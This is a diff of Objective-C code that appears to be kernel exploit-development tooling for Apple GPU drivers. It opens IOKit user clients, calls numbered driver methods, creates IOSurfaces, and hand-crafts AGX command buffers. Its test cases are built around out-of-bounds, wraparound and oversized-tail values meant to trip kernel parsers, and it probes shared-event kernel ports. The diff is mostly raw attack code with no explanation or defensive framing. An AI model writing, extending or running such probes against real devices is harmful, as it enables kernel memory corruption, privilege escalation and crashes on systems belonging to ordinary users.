@@ -1708,34 +1708,62 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                         // 3) AGX cmd_type=2/3/6/1/7 branch & IKOT 0x26 shared-event probes (fresh cq per test + 0x0c IODataQueue decode)
                         uint32_t evPort26 = 0;
                         kern_return_t evPortKr = (kern_return_t)0xe00002c7;
+                        kern_return_t evLuKr = (kern_return_t)0xe00002c7;
+                        kern_return_t ev32Kr = (kern_return_t)0xe00002c7;
+                        uint32_t evSidUsed = liveSid;
+                        IOSurfaceRef evFreshSurf = NULL;
                         if (srS_ac && liveSid != 0) {
                             kp_io_connect_t srEvConn = 0;
                             if (io->serviceOpen(srS_ac, mach_task_self(), 0, &srEvConn) == KERN_SUCCESS && srEvConn) {
+                                uint64_t evShmVa = 0; uint32_t evShmCnt = 1;
+                                ev32Kr = io->callMethod(srEvConn, 32, NULL, 0, NULL, 0, &evShmVa, &evShmCnt, NULL, NULL);
                                 uint64_t luEvIn = (uint64_t)liveSid;
                                 uint8_t *luEvOut = (uint8_t *)calloc(1, 0xc68);
                                 size_t luEvOutSz = 0xc68;
                                 if (luEvOut) {
-                                    io->callMethod(srEvConn, 4, &luEvIn, 1, NULL, 0, NULL, NULL, luEvOut, &luEvOutSz);
+                                    evLuKr = io->callMethod(srEvConn, 4, &luEvIn, 1, NULL, 0, NULL, NULL, luEvOut, &luEvOutSz);
+                                    if (evLuKr != KERN_SUCCESS) {
+                                        NSDictionary *evProps = @{
+                                            (__bridge NSString *)kIOSurfaceWidth: @64,
+                                            (__bridge NSString *)kIOSurfaceHeight: @64,
+                                            (__bridge NSString *)kIOSurfaceBytesPerElement: @4,
+                                            (__bridge NSString *)kIOSurfacePixelFormat: @((uint32_t)'BGRA')
+                                        };
+                                        evFreshSurf = IOSurfaceCreate((__bridge CFDictionaryRef)evProps);
+                                        if (evFreshSurf) {
+                                            evSidUsed = IOSurfaceGetID(evFreshSurf);
+                                            luEvIn = (uint64_t)evSidUsed;
+                                            luEvOutSz = 0xc68;
+                                            memset(luEvOut, 0, 0xc68);
+                                            evLuKr = io->callMethod(srEvConn, 4, &luEvIn, 1, NULL, 0, NULL, NULL, luEvOut, &luEvOutSz);
+                                        }
+                                    }
                                     free(luEvOut);
                                 }
-                                uint64_t evIn[2] = { (uint64_t)liveSid, 0ULL };
+                                uint64_t evIn[2] = { (uint64_t)evSidUsed, 0ULL };
                                 uint64_t evOut = 0;
                                 uint32_t evOutCnt = 1;
                                 evPortKr = io->callMethod(srEvConn, 35, evIn, 2, NULL, 0, &evOut, &evOutCnt, NULL, NULL);
-                                if (evPortKr == KERN_SUCCESS) evPort26 = (uint32_t)(evOut & 0xffffffffULL);
+                                if (evPortKr != KERN_SUCCESS) {
+                                    evIn[1] = 1ULL;
+                                    evOut = 0; evOutCnt = 1;
+                                    evPortKr = io->callMethod(srEvConn, 35, evIn, 2, NULL, 0, &evOut, &evOutCnt, NULL, NULL);
+                                }
+                                if (evPortKr == KERN_SUCCESS && evOut) evPort26 = (uint32_t)(evOut & 0xffffffffULL);
                                 io->serviceClose(srEvConn);
                             }
                         }
                         if (subHitSz > 0) {
-                            const char *c2Names[18] = {
+                            const char *c2Names[20] = {
                                 "c2_cnt1", "c2_max1", "c2_oob10e", "c2_hi15",
                                 "c3_cnt1", "c3_oob10e", "c3_wrap2c", "c3_wrap30",
                                 "c3_res_oob", "c3_res_wrap",
                                 "c3_f252_1", "c3_f252_oob", "c6_nonzero", "c1_probe",
-                                "c6_evport", "c6_evport_oob", "c1_grid", "c7_probe"
+                                "c6_evport", "c6_evport_oob", "c1_grid", "c1_grid_ext",
+                                "c7_probe", "c7_slice40"
                             };
                             uint8_t *cqTmpIn = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
-                            for (int ci = 0; ci < 18; ci++) {
+                            for (int ci = 0; ci < 20; ci++) {
                                 uint32_t qIdTmp = cqId;
                                 BOOL createdTmp = NO;
                                 if (cqTmpIn && cqHitSz >= 0x408) {
@@ -1762,21 +1790,27 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 }
                                 uint32_t ctype = 2U;
                                 uint32_t dataBytes = 0x488U;
+                                uint32_t tailBytes = 0U;
                                 if (ci >= 4 && ci <= 11) {
                                     ctype = 3U;
                                     dataBytes = 0x268U;
                                 } else if (ci == 12 || ci == 14 || ci == 15) {
                                     ctype = 6U;
                                     dataBytes = 0x40U;
-                                } else if (ci == 13 || ci == 16) {
+                                } else if (ci == 13 || ci == 16 || ci == 17) {
                                     ctype = 1U;
                                     dataBytes = 0x9a8U;
-                                } else if (ci == 17) {
+                                } else if (ci == 18) {
                                     ctype = 7U;
-                                    dataBytes = 0x9a8U;
+                                    dataBytes = 0U;
+                                    tailBytes = 0x9a8U;
+                                } else if (ci == 19) {
+                                    ctype = 7U;
+                                    dataBytes = 0x40U;
+                                    tailBytes = 0x9a8U;
                                 }
                                 uint32_t sliceBytes = dataBytes;
-                                uint32_t totalBytes = 8U + 0xc0U + sliceBytes;
+                                uint32_t totalBytes = 8U + 0xc0U + sliceBytes + tailBytes;
                                 uint32_t *ac = (uint32_t *)(uintptr_t)cmdShm[0];
                                 ac[0] = 0x10000U;
                                 ac[1] = totalBytes;
@@ -1837,7 +1871,7 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                 } else if (ctype == 1U) {
                                     uint32_t one = 1U;
                                     memcpy(cmdData + 0x00, &one, 4);
-                                    if (ci == 16) {
+                                    if (ci == 16 || ci == 17) {
                                         uint32_t noRes = 0xffffffffU;
                                         memcpy(cmdData + 0x24c, &noRes, 4);
                                         memcpy(cmdData + 0x254, &noRes, 4);
@@ -1847,12 +1881,27 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                                         memcpy(cmdData + 0x234, &tgSz, 4);
                                         uint32_t dims[6] = { 1U, 1U, 1U, 1U, 1U, 1U };
                                         memcpy(cmdData + 0x818, dims, sizeof(dims));
+                                        if (ci == 17) {
+                                            cmdData[0x1b8] |= 0x01U;
+                                            uint32_t sz1bc = 16U;
+                                            memcpy(cmdData + 0x1bc, &sz1bc, 4);
+                                            uint32_t grid3[6] = { 1U, 1U, 1U, 8U, 8U, 1U };
+                                            memcpy(cmdData + 0x1e0, grid3, sizeof(grid3));
+                                            uint32_t d1 = 1U;
+                                            memcpy(cmdData + 0x200, &d1, 4);
+                                            memcpy(cmdData + 0x230, &tgSz, 4);
+                                        }
                                     }
                                 } else if (ctype == 7U) {
+                                    // Stream parser advances past sliceBytes first; cmd_type=7 reads 0x9a8B from remaining stream
+                                    uint8_t *c7Body = cmdData + sliceBytes;
                                     uint32_t noRes = 0xffffffffU;
-                                    memcpy(cmdData + 0x254, &noRes, 4);
                                     uint32_t one = 1U;
-                                    memcpy(cmdData + 0x00, &one, 4);
+                                    memcpy(c7Body + 0x00, &one, 4);
+                                    memcpy(c7Body + 0x254, &noRes, 4);
+                                    if (sliceBytes >= 0x10U) {
+                                        memcpy(cmdData + 0x00, &one, 4);
+                                    }
                                 }
                                 kEnd = totalBytes;
                                 kSeg[0] = 1;
@@ -1904,10 +1953,11 @@ static void KPReleaseIOGPUShmem(const KPIOKitAPI *io,
                             }
                             if (cqTmpIn) free(cqTmpIn);
                         }
-                        [c2Res addObject:[NSString stringWithFormat:@"ev26=(kr=0x%x,p=0x%x)", evPortKr, evPort26]];
+                        [c2Res addObject:[NSString stringWithFormat:@"ev26=(s32=0x%x,lu=0x%x,sid=%u,kr=0x%x,p=0x%x)", ev32Kr, evLuKr, evSidUsed, evPortKr, evPort26]];
                         if (evPort26 != 0) {
                             mach_port_deallocate(mach_task_self(), (mach_port_t)evPort26);
                         }
+                        if (evFreshSurf) CFRelease(evFreshSurf);
                         free(cbIn);
                     }
                     if (nqKr == KERN_SUCCESS && nqOut[0]) {
